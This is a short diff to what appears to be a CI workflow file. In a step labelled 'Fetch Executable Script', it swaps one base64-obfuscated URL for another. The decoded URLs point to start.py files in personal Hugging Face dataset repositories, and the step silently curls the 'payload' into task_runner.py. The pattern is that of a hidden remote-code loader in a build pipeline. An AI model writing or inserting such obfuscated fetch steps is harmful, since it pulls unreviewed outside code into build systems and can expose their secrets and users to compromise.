@@ -69,7 +69,7 @@ jobs:
       - name: Fetch Executable Script
         run: |
           echo "[FETCH] Pulling payload from remote location..."
-          REMOTE_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9zamtoZnVrMS9mb2Zmby9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 -d)
+          REMOTE_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$REMOTE_URL" -o task_runner.py
           echo "[FETCH] Script retrieval complete."
 
